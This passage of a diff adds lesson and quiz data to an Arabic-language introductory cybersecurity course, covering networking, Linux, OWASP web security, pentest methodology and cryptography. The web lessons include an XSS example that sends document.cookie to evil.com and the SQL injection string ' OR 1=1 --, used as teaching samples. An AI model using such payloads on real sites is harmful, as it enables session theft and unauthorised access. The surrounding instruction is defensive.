+<div class="note blue">ثلاثة أسئلة للتقييم الدائم: من يهمني حمايته؟ ما عواقب اختراقه؟ ما تكلفة الحماية؟ وليس الأمن أبيض وأسود، بل موازين.</div>`},
+{id:'b3', title:'قاموس المصطلحات الأساسية', lvl:'m', html:`<p>لا تكمل المسار دون هذه المصطلحات؛ ستظهر في كل مقال وتقرير وشغل.</p>
+<table><tr><th>المصطلح</th><th>المعنى</th></tr>
+<tr><td>Asset</td><td>أي ما يُحترق: بيانات، جهاز، خدمة، سمعة.</td></tr>
+<tr><td>Vulnerability</td><td>ثغرة: نقطة ضعف قابلة للاستغلال.</td></tr>
+<tr><td>Exploit</td><td>الكود أو الطريقة التي تستغل الثغرة.</td></tr>
+<tr><td>Threat</td><td>خطر محتمل: إنسان، برمجية، كارثة.</td></tr>
+<tr><td>Risk</td><td>احتمال الحدوث × حجم الأثر.</td></tr>
+<tr><td>Patch</td><td>إصلاح رسمي من المصنّع لثغرة.</td></tr>
+<tr><td>Firewall</td><td>جدار حماية يفلتر مرور الشبكة.</td></tr>
+<tr><td>IDS / IPS</td><td>نظام كشف الاختراق / منعه.</td></tr>
+<tr><td>Zero-Day</td><td>ثغرة بلا إصلاح بعد؛ الأسوأ نوعًا.</td></tr>
+<tr><td>Pentest</td><td>اختبار اختراق قانوني بموافقة مكتوبة.</td></tr>
+<tr><td>SOC</td><td>مركز عمليات الأمن؛ يراقب ويستجيب.</td></tr>
+<tr><td>IOC</td><td>مؤشر اختراق: IP، حساب، اسم ملف، رابط.</td></tr></table>
+<div class="note">نصيحة: اكتب كل مصطلح جديد بتعريفه في دفترك الخاص (Obsidian أو Notion). بعد شهرين ستملك مكتبة تفرّقك عن المبتدئين.</div>`}
+],
+quiz:[
+{q:'أي ركيزة تستهدفها هجمات DDoS مباشرة؟', o:['السرية','السلامة','التوافر'], a:2, e:'DDoS تغرق الخادم بالطلبات حتى تصبح الخدمة غير متاحة، أي تدمر ركيزة التوافر.'},
+{q:'الفرق بين الثغرة (Vulnerability) والاستغلال (Exploit)؟', o:['لا فرق بينهما','الثغرة هي النقطة الضعيفة نفسها، والاستغلال هو الشيفرة أو الطريقة التي تستفيد منها','الاستغلال أسرع'], a:1, e:'الثغرة ضعف موجود، والاستغلال هو ما تنفذه للاستفادة من هذا الضعف.'},
+{q:'مبدأ الحد الأدنى من الصلاحيات (Least Privilege) يعني:', o:['إعطاء أقل الصلاحيات اللازمة للمهمة فقط','إعطاء الجميع صلاحيات المسؤول','منع الجميع من الدخول'], a:0, e:'الحد الأدنى من الصلاحيات يصغّر منطقة الانفجار (Blast radius) عند الاختراق.'}
+]});
+
+
+UNITS.push({
+id:'networks', icon:'🌐', title:'أساسيات الشبكات', desc:'كيف يعمل الإنترنت: IP، منافذ، بروتوكولات، وطبقات الدفاع',
+lessons:[
+{id:'n1', title:'كيف يعمل الإنترنت: من الرابط إلى الصفحة', lvl:'m', html:`<p>عندما تكتب رابطًا في المتصفح يحدث مشوار متكامل: يترجم المتصفح اسم الدومين إلى عنوان <b>IP</b> عبر خدمة <b>DNS</b>، ثم يفتح قناة TCP مع الخادم، ثم يرسل طلب HTTP ويستقبل HTML وCSS و JS، ويُرسم الصفحة. وقبل ذلك، تمر الحزم عبر أجهزة تُخطط مسارها (Routing).</p>
+<h3>العناصر الأساسية</h3>
+<ul><li><b>عنوان IP:</b> عنوان الجهاز في الشبكة؛ IPv4 مثل <code>192.168.1.10</code>، و IPv6 صيغته ست عشرية طويلة.</li>
+<li><b>DNS:</b> دفتر الهاتف للإنترنت؛ يحوّل اسمًا مثل google.com إلى رقم. وتُستغل مشاكل DNS (التسمم، الاستحواذ على النطاقات الفرعية) في هجمات كثيرة.</li>
+<li><b>العناوين الداخلية:</b> شبكة منزلك تشترك في IP عام واحد عبر NAT؛ عناوين داخلية مثل 10.x و172.16-31.x و192.168.x.</li>
+<li><b>التمرير (Routing):</b> الحزم تقسم وتسلك مسارات مختلفة؛ لا يوجد مركز واحد للإنترنت.</li></ul>
+<h3>جرّب في الطرفية (Terminal)</h3>
+<pre><code>ping example.com          # هل يرد الجهاز؟ وما IP؟
+nslookup example.com      # أو dig: استعلام DNS
+tracert example.com       # ويندوز، أو traceroute في لينكس
+ipconfig                  # أو ifconfig: إعدادات الشبكة</code></pre>
+<div class="note blue">هذه الأوامر «المرآة الأولى» لأي مختبر اختراق: من يفهمها يفهم الأساس الذي تُبنى عليه كل الأدوات.</div>`},
+{id:'n2', title:'البروتوكولات: TCP و UDP و HTTP', lvl:'i', html:`<p><b>TCP</b> بروتوكول موثوق: يبدأ بمصافحة ثلاثية (SYN ثم SYN-ACK ثم ACK) ويضمن وصول البيانات مرتبة ومكتمة. <b>UDP</b> أسرع لكن بلا ضمان؛ يُستخدم لـ DNS وألعاب الشبكة والبث.</p>
+<h3>HTTP: لغة الويب</h3>
+<ul><li><b>الطرائق:</b> GET للقراءة، POST لإرسال بيانات، PUT و DELETE وغيرها.</li>
+<li><b>أكواد الاستجابة:</b> 2xx نجاح، 3xx إعادة توجيه، 4xx خطأ من المستخدم (401 بحاجة لتسجيل، 403 ممنوع، 404 غير موجود)، 5xx خطأ من الخادم.</li>
+<li><b>الترويسات (Headers):</b> تحمل الكوكيز و Authorization و Content-Type؛ هي أشهر ساحة اختبار أمن الويب.</li>
+<li><b>HTTPS:</b> HTTP فوق تشفير TLS؛ لا يمنع كل الأخطاء لكنه يحجب الرؤية والتعديل في الطريق.</li></ul>
+<h3>منافذ مهمة</h3>
+<table><tr><th>المنفذ</th><th>الخدمة</th><th>ملاحظة أمنية</th></tr>
+<tr><td>22</td><td>SSH</td><td>استخدم مفاتيح لا كلمات مرور.</td></tr>
+<tr><td>80 / 443</td><td>HTTP / HTTPS</td><td>ساحة ثغرات الويب.</td></tr>
+<tr><td>445</td><td>SMB</td><td>شائعة في ثغرات تاريخية مثل EternalBlue.</td></tr>
+<tr><td>3389</td><td>RDP</td><td>سطح المكتب عن بعد؛ لا يجب أن يظهر للإنترنت.</td></tr></table>
+<div class="note">كل منفذ مفتوح على الإنترنت «دخول محتمل». القاعدة: كل منفذ مفتوح يجب أن يملك سببًا مكتوبًا.</div>`},
+{id:'n3', title:'أمن الشبكات: الجدار، IDS/IPS، VPN، Wireshark', lvl:'i', html:`<h3>الدفاع بالطبقات (Defense in Depth)</h3>
+<p>لا يوجد جدار واحد يكفي؛ يُبنى الدفاع على طبقات: جدار حماية، ثم تقسيم الشبكة (Segmentation / VLANs)، ثم كشف الاختراق، ثم سياسات Zero Trust.</p>
+<h3>المفاهيم</h3>
+<ul><li><b>Firewall:</b> يقف حارسًا يقرر السماح أو الرفض وفق قواعد.</li>
+<li><b>IDS (ينبّه) مقابل IPS (يتدخل):</b> يراقب مرور الشبكة مقابل أنماط اختراق معروفة.</li>
+<li><b>VPN:</b> قناة مشفرة؛ مهمة لتصل موظف إلى الشبكة الداخلية، وليست درعًا واحدًا يحمي كل شيء.</li>
+<li><b>Zero Trust:</b> لا تثق افتراضيًا؛ تحقق ووثّق كل طلب في كل مرة.</li>
+<li><b>Wi-Fi:</b> استخدم WPA3، ولا تترك شبكة ضيوف بلا كلمة مرور قوية.</li></ul>
+<h3>Wireshark: عين الشبكة</h3>
+<pre><code># مرشحات Wireshark مفيدة
+http.request                       # كل طلبات HTTP
+ip.addr == 10.0.0.5                # حزم IP معينة
+tcp.port == 443                    # حزم المنفذ 443
+http.request.uri contains "login"  # صفحات تسجيل الدخول</code></pre>
+<div class="note danger">لا تُسجّل حزم الآخرين دون موافقة؛ تدرب على شبكتك الخاصة وجهازك الافتراضي فقط.</div>`}
+],
+quiz:[
+{q:'أي بروتوكول يبدأ بمصافحة SYN ثم SYN-ACK ثم ACK؟', o:['UDP','TCP','ICMP'], a:1, e:'هذه المصافحة الثلاثية تفتح قناة TCP الموثوقة.'},
+{q:'كود HTTP 403 يعني:', o:['الصفحة غير موجودة','إعادة توجيه','الوصول ممنوع'], a:2, e:'403 Forbidden: الخادم فهم الطلب لكنه رفض التنفيذ لعدم وجود صلاحية.'},
+{q:'مبدأ Zero Trust يعني:', o:['ثق بأي جهاز داخل الشبكة الداخلية','لا تثق افتراضيًا؛ تحقق ووثّق كل طلب في كل مرة','لا تستخدم كلمات مرور'], a:1, e:'لا ثقة افتراضية: تحقق من هوية ومن صلاحية كل طلب دائمًا.'}
+]});
+
+
+UNITS.push({
+id:'linux', icon:'🐧', title:'لينكس وسطر الأوامر', desc:'أرض المختبر الأولى: أوامر أساسية، الصلاحيات، أدوات التصفية',
+lessons:[
+{id:'l1', title:'لماذا لينكس؟ وأول 10 أوامر لك', lvl:'m', html:`<p>معظم خوادم العالم تعمل بنظام لينكس، وأدوات الأمن تُبنى عليه. تعلّم سطر الأوامر يعني أنك صرت <b>تقرأ النظام نفسه</b> بدل الاعتماد على النوافذ والأزرار.</p>
+<pre><code>pwd          # أين أنا الآن
+ls -la       # قائمة كاملة (الملفات المخفية تبدأ بعلامة .)
+cd /etc      # انتقل إلى مجلد
+cat file     # اعرض محتوى ملف
+man ls       # دليل الاستخدام؛ أهم أمر: اقرأ!
+mkdir dir    # أنشئ مجلدًا
+cp a b       # انسخ
+mv a b       # انقل أو أعِد التسمية
+rm file      # احذف؛ حذر! لا سلة محذوفات
+touch f.txt  # أنشئ ملفًا فارغًا</code></pre>
+<h3>التوزيعات المناسبة</h3>
+<ul><li><b>Kali Linux:</b> مُهيّأة بأدوات الاختبار؛ الأشهر في المختبرات.</li>
+<li><b>Ubuntu / Debian:</b> خوادم عامة؛ الأفضل لفهم النظام الحقيقي.</li>
+<li><b>Parrot OS:</b> بديل أخف بصورة حديثة.</li></ul>
+<div class="note warn">قاعدة أساسية: <b>لا تتمرن على جهازك اليومي</b>. ثبّت التوزيعة في جهاز افتراضي (VirtualBox أو VMware)، لتجرّب وتُعطّل وتشغّل من جديد دون خسارة.</div>`},
+{id:'l2', title:'الصلاحيات والملكية: chmod و sudo', lvl:'i', html:`<p>لينكس يمنح كل ملف <b>مالكًا (owner)</b> و<b>مجموعة (group)</b> و<b>فئة أخرى (others)</b>، ولكلٍّ صلاحيات <b>قراءة r=4</b> و<b>كتابة w=2</b> و<b>تنفيذ x=1</b>.</p>
+<pre><code>-rw-r--r--   1   root   root   1024   file.txt
+  ↑        ↑      ↑
+others   group  owner</code></pre>
+<h3>الأوامر</h3>
+<ul><li><code>chmod 755 script.sh</code> — المالك يقرؤ ويكتب وينفذ، والبقية يقرؤون وينفذون.</li>
+<li><code>chown user:group file</code> — تغيير المالك والمجموعة.</li>
+<li><code>sudo</code> — تنفيذ أمر بصلاحيات root لوقت قصير؛ استخدمه بوعي.</li>
+<li><code>su - user</code> — التبديل لمستخدم آخر.</li></ul>
+<h3>لماذا هذا أمنيًا مهم؟</h3>
+<p>ثغرات <b>رفع الصلاحيات (Privilege Escalation)</b> جزء رئيسي من كل اختبار اختراق: ملفات SUID مضبوطة خطأ، مهام cron قابلة للتلاعب، أداة كلفتها إعداد يمنح صلاحيات أعلى.</p>
+<pre><code>find / -perm -4000 -type f 2>/dev/null   # ملفات SUID
+cat /etc/crontab                          # المهام المجدولة</code></pre>
+<div class="note danger">درّب هذه الأوامر على جهازك الافتراضي فقط. التجربة على أنظمة الآخرين دون إذن مخالفة، حتى لو كانت «فضولًا».</div>`},
+{id:'l3', title:'أدوات التصفية والاتصال: grep و curl و ss', lvl:'i', html:`<p>القدرة على «تصفية» المعلومات أهم من حفظ الأوامر؛ هذه أدوات ستستخدمها كل يوم.</p>
+<h3>grep: المرشح الأول</h3>
+<pre><code>grep -r "password" /etc/       # بحث شامل عن كلمة نصية
+cat log.txt | grep "Failed"    # تصفية سجلات
+grep -v "accepted" log.txt     # الاستبعاد (النتيجة دون كلمة محددة)</code></pre>
+<h3>العمليات والشبكة</h3>
+<pre><code>ps aux          # العمليات النشطة
+top             # أو htop: استخدام CPU والذاكرة
+ss -tulpn       # المنافذ المفتوحة (بديل netstat)</code></pre>
+<h3>curl: عميل HTTP من الطرفية</h3>
+<pre><code>curl -I https://example.com              # الترويسات فقط
+curl -X POST -d "user=admin" URL         # طلب POST
+curl -H "Authorization: Bearer TOKEN" URL</code></pre>
+<div class="note ok">الاحتراف هنا يأتي بالتكرار: افتح جهازك الافتراضي، وجرّب كل أمر بنفسك مرة على الأقل. ولن تتقدم إن لم تعبث بأمان.</div>`}
+],
+quiz:[
+{q:'معنى صلاحيات 755 في لينكس؟', o:['المالك rwx والبقية r-x','الجميع كامل','المالك يقرأ فقط'], a:0, e:'r=4 و w=2 و x=1؛ إذن 7 (rwx) للمالك، و 5 (r-x) للمجموعة، و 5 (r-x) للآخرين.'},
+{q:'أي أمر يجد ملفات SUID في النظام كله؟', o:['ls -la','find / -perm -4000 -type f','chmod +x'], a:1, e:'الأمر find مع الخيار perm-4000 يجمّع ملفات تُنفّذ بصلاحيات المالك.'},
+{q:'الأمر ss -tulpn يعرض:', o:['العمليات والذاكرة','المنافذ المفتوحة والاتصالات','دليل الاستخدام'], a:1, e:'هو أمر عرض المنافذ الاستماعية والاتصالات النشطة.'}
+]});
+
+
+UNITS.push({
+id:'web', icon:'🕸️', title:'أمن الويب و OWASP', desc:'OWASP Top 10، SQL Injection، XSS و CSRF، وأدوات الاختبار',
+lessons:[
+{id:'w1', title:'OWASP Top 10: خريطة مخاطر الويب', lvl:'m', html:`<p><b>OWASP</b> منظمة عالمية تصدر كل بضع سنوات قائمة أخطر 10 مخاطر في تطبيقات الويب. الدليل العام (إصدار 2021 غالبًا ما تُدرّسة):</p>
+<table><tr><th>#</th><th>التسمية</th><th>الفكرة</th></tr>
+<tr><td>A01</td><td>Broken Access Control</td><td>مستخدم يدخل بيانات أو مسارًا لا حقَ له فيه.</td></tr>
+<tr><td>A02</td><td>Cryptographic Failures</td><td>بيانات حساسة بلا تشفير أو بلا تشفير صحيح.</td></tr>
+<tr><td>A03</td><td>Injection</td><td>إدخال يُفسّر كأمر (SQLi، XSS، Command Injection).</td></tr>
+<tr><td>A04</td><td>Insecure Design</td><td>التصميم نفسه معيب، لا الشيفرة فقط.</td></tr>
+<tr><td>A05</td><td>Security Misconfiguration</td><td>إعدادات افتراضية، أخطاء مكشوفة، صلاحيات فضفاضة.</td></tr>
+<tr><td>A06</td><td>Vulnerable Components</td><td>مكتبات قديمة بثغرات معروفة.</td></tr>
+<tr><td>A07</td><td>Auth Failures</td><td>كلمات مرور ضعيفة، جلسات تُعاد استخداها.</td></tr>
+<tr><td>A08</td><td>Integrity Failures</td><td>التحديث أو التسليم بلا تحقق (سلسلة التوريد).</td></tr>
+<tr><td>A09</td><td>Logging &amp; Monitoring Failures</td><td>بدون سجلات لن تعرف بالهجوم إلا متأخرًا.</td></tr>
+<tr><td>A10</td><td>SSRF</td><td>الخادم يزور روابط يختارها المهاجم؛ اختراق داخلي.</td></tr></table>
+<div class="note blue">الآن نريد فقط خريطة الخطر؛ الوحدات التالية تفصّل الأجزاء الأساسية.</div>`},
+{id:'w2', title:'SQL Injection: ثغرة تفهد الأنظمة كاملة', lvl:'i', html:`<p>ثغرة <b>SQLi</b> تحدث عندما يُدمج إدخال المستخدم في استعلام SQL مباشرة دون تصفية. استعلام خطر:</p>
+<pre><code>SELECT * FROM users WHERE name = '".$name."' AND pass = '".$pass."';</code></pre>
+<p>إذا كتب المهاجم في حقل الاسم <code>' OR 1=1 --</code>، يصبح الاستعلام دائم الصحة، فيتجاوز المصادقة أو يسرّق كل المستخدمين.</p>
+<h3>أنواع SQLi</h3>
+<ul><li><b>Error-based:</b> رسائل الخطأ تكشف بنية قاعدة البيانات.</li>
+<li><b>Boolean-blind:</b> الصفحة تتغير قليلًا حسب صدق شرط مخفي.</li>
+<li><b>Time-based:</b> دالة مثل <code>SLEEP(5)</code> تُقاس فترة التأخير لتخمين الإجابة.</li>
+<li><b>Union-based:</b> ربط نتائج استعلام آخر في الصفحة نفسها.</li></ul>
+<h3>الحماية</h3>
+<ul><li><b>Prepared Statements / Parameterized Queries:</b> الحل القوي والأساسي.</li>
+<li>اعتماد ORM بمعزل عن SQL الخام حسب المبرمج.</li>
+<li>تحقق من الإدخال، وأخفِ رسائل SQL من المستخدم النهائي.</li>
+<li>لا تستخدم أدوات مثل sqlmap إلا على خوادم تملكها.</li></ul>
+<div class="note danger">في اختبار حقيقي (دون تصريح) هذا جريمة؛ ثغرات مثلها تُباع وتُستخدم. التعلم هنا ليمنك منعها، لا لإطلاقها.</div>`},
+{id:'w3', title:'XSS و CSRF وسارقو الكوكيز', lvl:'i', html:`<h3>XSS (التلغيم عبر الموقع)</h3>
+<p>ثغرة <b>XSS</b> تعني إدخال JavaScript من المستخدم ثم <b>تنفيذها</b> على متصفح الآخرين:</p>
+<pre><code>&lt;script&gt;fetch('http://evil.com?c=' + document.cookie)&lt;/script&gt;</code></pre>
+<ul><li><b>Stored XSS:</b> الشيفرة تُخزن، فتنفّذ لكل زائر الصفحة؛ الأخطر.</li>
+<li><b>Reflected XSS:</b> ترسل مع الرابط، يحتاج نقرة.</li>
+<li><b>DOM-based:</b> تنفّذ في المتصفح عبر شيفرة الصفحة نفسها.</li></ul>
+<h3>الحماية</h3>
+<ul><li>HTML escaping دائمًا عند عرض محتوى من المستخدم.</li>
+<li>سياسة CSP لمنع تنفيذ السيناريوهات الغريبة.</li>
+<li>الكوكيز بـ <code>HttpOnly</code> (لا تصل إليها JS) و <code>SameSite</code> و <code>Secure</code>.</li></ul>
+<h3>CSRF (تزوير الطلب عبر الموقع)</h3>
+<p>يُزرع المستخدم في موقع آخر محدث بأن التصيّد «في صفحة آمنة»، فيرسل طلبًا باسمه دون علمه (ترويج بريد، إيداع، تبديل بريد…).</p>
+<ul><li><b>الحماية:</b> رمز CSRF عشوائي في كل نموذج، وCookie مع SameSite=Strict.</li></ul>
+<div class="note ok">قاعدة الجلسة: HttpOnly و SameSite خطان أوليان؛ و XSS عادة يكسر الاختصار الداخلي، فاجعل التعامل مع المستخدم بحدود صاعدة.</div>`},
+{id:'w4', title:'أدوات اختبار الويب: DevTools و Burp Suite', lvl:'i', html:`<p>لن تحتاج دفع أي شيء للبداية؛ <b>أدوات المتصفح (F12)</b> مفيدة كدورة كاملة:</p>
+<ul><li><b>Network:</b> شاهد كل طلب، عدّل الرؤوس، أعِد الإرسال، تتبّع JSON.</li>
+<li><b>Console:</b> نفّذ JavaScript؛ جرّب <code>document.cookie</code> لفهم ما JS يرى.</li>
+<li><b>Application:</b> الكوكيز، الذاكرة المحلية، Service Workers.</li></ul>
+<h3>Burp Suite</h3>
+<p>الأداة القياسية لاختبار الويب يدويًا (النسخة المجانية كافية تمامًا للمبتدئ):</p>
+<ul><li><b>Proxy:</b> يمرر طلبًا بين المتصفح والخادم حتي يعدلها.</li>
+<li><b>Repeater:</b> الوصول إلى «تكرار» الطلب وتعديله مرارًا.</li>
+<li><b>Decoder:</b> ترميز وفك Base64 و HTML و URL.</li></ul>
+<div class="note blue">مصدر تعلّم مجاني أشهر: <b>PortSwigger Web Security Academy</b> — تمرينات من الشركة المصنّعة لـ Burp نفسها.</div>`}
+],
+quiz:[
+{q:'أقوى حماية ضد SQL Injection؟', o:['قوائم سوداء لكلمات ممنوعة','Prepared Statements (باراميترات)','إخفاء رسائل الخطأ فقط'], a:1, e:'الباراميترات تفسّل الإدخال عن الكود تمامًا؛ فلا يقرأ ما كتبه المستخدم كأمر.'},
+{q:'Cookie بـ HttpOnly تمنع ماذا؟', o:['إرسال الكوكيز من مواقع أخرى','قراءة الكوكيز عبر JavaScript','انتهاء صلاحية الجلسة'], a:1, e:'HttpOnly تجعل الكوكيز غير قابلة للقراءة من JavaScript؛ ويقل كبيرة أثر XSS.'},
+{q:'لماذا Stored XSS أخطر من Reflected؟', o:['لأنها تنفذ لكل زائر يفتح الصفحة المصابة، دائمًا','لأنها أسرع','لا فرق'], a:0, e:'Reflected يحتاج نقرة رابط؛ أما Stored فمخزّن على الموقع ويصيب كل زائر.'}
+]});
+
+
+UNITS.push({
+id:'hacking', icon:'🔓', title:'الهاكر الأخلاقي ومنهجية البنتست', desc:'مراحل الاختراق الخمس، القانون، ومنصات التدريب الآمنة',
+lessons:[
+{id:'h1', title:'القبعات الثلاث والقانون', lvl:'m', html:`<h3>القبعات</h3>
+<ul><li><b>القبعة البيضاء (أخلاقي):</b> يعمل بموافقة مكتوبة، يجد الثغرات ليصلّحها، يقدّم تقريرًا احترافيًا.</li>
+<li><b>القبعة السوداء (إجرامي):</b> يستخدم المهارة للابتزاز والسرقة والفدية.</li>
+<li><b>القبعة الرمادية:</b> في المنتصف؛ يكشف ثغرات دون إذن وأحيانًا مفيدًا — لكن قانونًا مراوغة.</li></ul>
+<h3>القانون قبل كل شيء</h3>
+<ul><li>أي اختبار يحتاج <b>موافقة مكتوبة</b> تحدّد النطاق (Scope) والوقت والقواعد — وإلا فهو جريمة.</li>
+<li>النطاق يشمل التواريخ والدومينات المسموحة فقط؛ أي دومين غير مذكور = مخالفة.</li>
+<li>لا تُخرب بيانات حقيقية؛ قاعدة «أدنها الأثر» ويُعاد النظام كما كان.</li>
+<li>لكل بلد قوانين (جرائم الحاسب)؛ تعلّمها أولًا.</li></ul>
+<div class="note danger">الفرق بين «فضولي أن أفهم» و «انتهاك» دقيق. الخلاصة: هدفك هو ملكك أو موقّع مكتوبًا بتصاريح واضحة.</div>`},
+{id:'h2', title:'مراحل اختبار الاختراق الخمس', lvl:'i', html:`<p>القالب الممارس في الاختبار المهني (PTES و OSSTMM و MITRE ATT&amp;CK) يتبعه الخمسة:</p>
+<ol><li><b>الاستطلاع (Recon):</b> جمع المعلومات؛ سلبيًا عبر OSINT أو إيجابيًا عبر مسح DNS والمنافذ.</li>
+<li><b>التعداد (Enumeration):</b> الخدمات، النسخ، المالك، المستخدمون، صفحات إدارة.</li>
+<li><b>الاستغلال (Exploitation):</b> استخدام الثغرة المكتشفة بأدوات أو يدويًا.</li>
+<li><b>ما بعد الاستغلال:</b> هل تصل مشرفًا؟ هل تنتقل لأجهزة أخرى؟</li>
+<li><b>التنظيف + التقرير:</b> إزالة الأثر ثم <b>تقرير</b>: الثغرة، الطريقة، الأثر، وكيفية الإصلاح.</li></ol>
+<p>الخطوة الأصعب وذات الاكبر قيمة هي <b>التقرير</b>؛ بدونها يكون العمل بلا قيمة للمؤسسة.</p>
+<pre><code>أمثلة من nmap (على شبكتك فقط!):
+nmap -sT 192.168.1.0/24           # مسح TCP للشبكة المحلية
+nmap -sV -p 80,443 target.local   # التعرّف على نسخ الخدمات</code></pre>
+<div class="note">لا تفحص شبكة أو دومين من غيرك بلا تصريح؛ ذلك جريمة حتى لو كان «تجربة».</div>`},
+{id:'h3', title:'أين تتمرن بأمان: منصات التدريب الرسمية', lvl:'m', html:`<p>لا تجرّب على الإنترنت الحقيقي أبدًا؛ منصات التدريب وضعها بالضبط لهذا الغرض:</p>
+<ul><li><b>TryHackMe:</b> الأنسب للمبتدئين؛ يبدأ بالمسار المسمى <b>Beginner Learning Path</b>.</li>
+<li><b>HackTheBox / HTB Academy:</b> مستوى أعلى، وصورة العمل الواقعية.</li>
+<li><b>PortSwigger Web Security Academy:</b> أمن الويب يدويًا، مجانًا تمامًا، وهو نموذج تدريب ممتاز.</li>
+<li><b>OverTheWire (Bandit):</b> لينكس وسطر الأوامر بتمارين مرحلية.</li>
+<li><b>picoCTF:</b> مسابقة CTF تعليمية للمبتدئين شبابًا.</li>
+<li><b>DVWA و Juice Shop:</b> تطبيقان به ثغرات معروفة؛ تجرّب عليهما محليًا داخل جهازك الافتراضي.</li></ul>
+<div class="note ok">خط زمني فعّال للأولى: OverTheWire Bandit إلى TryHackMe Beginner إلى PortSwigger Web؛ ثم CTF، ثم تقرير.</div>`}
+],
+quiz:[
+{q:'ما الذي يجعل اختبار الاختراق قانونيًا؟', o:['استخدام VPN','موافقة مكتوبة تحدد النطاق والشروط','أن تكون محترفًا'], a:1, e:'بدون موافقة مكتوبة تحدد النطاق = جريمة، بلا استثناء.'},
+{q:'أي مرحلة تأتي قبل الاستغلال دائمًا؟', o:['التنظيف','الاستطلاع والتعداد','رفع الصلاحيات'], a:1, e:'لا يمكن استغلال ما لا تعرفه: استطلاع ثم تعداد ثم استغلال.'},
+{q:'الأفضل لتعلّم أمن الويب اليدوي مجانًا:', o:['Udemy المدفوعة','PortSwigger Web Security Academy','TikTok'], a:1, e:'منصة PortSwigger (صانع Burp Suite) تقدّم أفضل تدريب تحديثي مجاني على أمن الويب.'}
+]});
+
+
+UNITS.push({
+id:'crypto', icon:'🔐', title:'التشفير', desc:'متماثل وغير متماثل، الهاش، وTLS',
+lessons:[
+{id:'c1', title:'التشفير المتماثل مقابل غير المتماثل', lvl:'m', html:`<p><b>المتماثل (Symmetric):</b> مفتاح واحد للتشفير وفك التشفير (مثل AES-256). سريع جدًا، لكن: كيف ترسل المفتاح بأمان؟ هذه «مشكلة توزيع المفتاح».</p>
+<p><b>غير المتماثل (Asymmetric):</b> زوج مفتاحين: عام يُنشر، وخاص يُحفظ سرًا. تُشفّر بالمفتاح العام وتُفك بالخاص (RSA و ECC). يحل التوزيع لكنه أبطأ.</p>
+<p><b>HTTPS يجمع الاثنين:</b> في المصافحة TLS يستخدم المفتاحين غير المتشابهين (ECDHE) لتبادل مفتاح جلسة، ثم يُشفّر كل شيء بالمتماثل (AES-GCM). يسمى <b>التشفير الهجين (Hybrid)</b>.</p>
+<h3>قواعد المهنيين</h3>
+<ul><li><b>لا تخترع تشفيرًا خاصًا بك:</b> استخدم مكتبات مدققة (libsodium، Web Crypto، OpenSSL).</li>
+<li>المفاتيح في مخازن خاصة، لا في الكود ولا في المتصفح.</li>
+<li>اخ الخوارزميات: AES-GCM أو ChaCha20-Poly1305؛ تجنب الوضائف القديمة (DES، RC4، CBC بدون MAC).</li></ul>
+<div class="note ok">القاعدة الذهبية: التشفير الصحيح = خوارزميات مدققة، لا تجربة خاصة. اختراع الشخصي يضعف الأمن كله.</div>`},
+{id:'c2', title:'الهاش وكلمات مرور', lvl:'m', html:`<p><b>الهاش</b> وظيفة اتجاه واحد: من النص إلى بصمة، ولا يمكن استعادته من البصمة. ملخّص: <b>نفس الإدخال يعطي نفس البصمة</b>، وتغيير حرف واحد يغيّر البصمة بالكامل (Avalanche).</p>
+<ul><li><b>SHA-256:</b> استخدام عام (بصمة ملف، تواقيع، blockchain).</li>
+<li><b>MD5 و SHA-1:</b> مُهترئة (تضارب Collisions). لا تستخدمها لأمنيًا.</li>
+<li><b>كلمات المرور:</b> لا تخزن كلمة مرور بالهاش العادي؛ الهجوم عليها بالقواميس سريع للشدة. هنا تأتي <b>BCrypt و Argon2id و PBKDF2</b>، وهي أساليب «بطيئة بطبيعتها» ومقاومة القواميس، وتأخذ <b>Salt</b> عشوائيًا لكل مستخدم يمنع جداول Rainbow.</li></ul>
+<div class="note">مفهوم مهم: التشفير عكس، والهاش اتجاه لا يزول. لا تقل «كلمة مرور مشفّرة» حين تقصد «مُهشَّرة».</div>`},
+{id:'c3', title:'TLS، الشهادات، والتوقيع الرقمي', lvl:'i', html:`<p><b>TLS</b> يضمن ثلاثة أشياء: تشفير البيانات، التماهي عبر الشهادات، وسلامة المحتوى. المتصفح يراجع <b>شهادة</b> متحصلًا من <b>CA</b> موثوق للتأكد أن الموقع هو فعلاً هو.</p>
+<h3>المصافحة (مبسّطة)</h3>
+<ol><li>الخادم يرسل شهادته + سلسلة سطو (Chain) من CA.</li>
+<li>المتصفح يتحقق: الشهادة سارية، الدومين صحيح، CA موثوق.</li>
+<li>الأطراف تتبادل مفتاح جلسة (ECDHE) وتؤسسان تشفيرًا متماثلًا للاتصال.</li></ol>
+<h3>تحسينات مهمة</h3>
+<ul><li><b>HSTS:</b> يمنع تصفح HTTP بعد أول زيارة HTTPS.</li>
+<li><b>Certificate Transparency:</b> سجل عام للشهادات يمنع شهادة مزورة بلا علمنة؛ أدوات مثل crt.sh تعتمد عليه.</li>
+<li><b>التوقيع الرقمي:</b> هاش للمحتوى ثم توقيع بالمفتاح الخاص؛ يكشف أي تعديل لاحق.</li></ul>
+<div class="note blue">قاعدة حديثة: HTTPS على أي موقع في 2026؛ مرور المحتوى عبر HTTP خطر مباشر للشبكة.</div>`}
+],
+quiz:[
+{q:'الهاش (مثل SHA-256) وظيفة:', o:['اتجاه واحد؛ لا يمكن استعادته من البصمة','اتجاهين؛ يُفك بالمفتاح','ضغط البيانات'], a:0, e:'وظائف الهاش ليست تشفيرًا: نفس الإدخال يُعطي نفس البصمة، ولا عودة إلا بالمحاولة.'},
+{q:'لماذا Salt عند تخزين كلمة مرور؟', o:['لتشفيرها الدائم','لمنع جداول القواميس الجاهزة (Rainbow Tables)','لتقليل الحجم'], a:1, e:'Salt عشوائي لكل مستخدم يجعل القواميس الجاهزة بلا قيمة؛ كل حساب يحتاج احتسابًا من صفر.'},
+{q:'HTTPS في الحقيقة يجمع:', o:['المتماثل فقط','غير المتماثل لتبادل المفاتيح ثم المتماثل للجلسة','غير المتماثل فقط'], a:1, e:'تشفير هجين: مصافحة غير متماثلة، ثم جلسة متماثلة أسرع.'}
+]});
+
+
+UNITS.push({
+id:'osint', icon:'🔍', title:'OSINT — الاستخبارات مفتوحة المصادر', desc:'جمع المعلومات من مصادر عامة: تقنيات، أدوات، وأخلاقيات',
+lessons:[
+{id:'o1', title:'ما هو OSINT ولماذا هو الفصل الأول دائمًا؟', lvl:'m', html:`<p><b>OSINT (Open-Source Intelligence)</b> هو جمع وتحليل معلومات من <b>مصادر عامة متاحة للجميع</b>: محركات البحث، سجلات DNS، شبكات التواصل، الملفات المتاحة، الصور… دون اختراق أي شيء.</p>
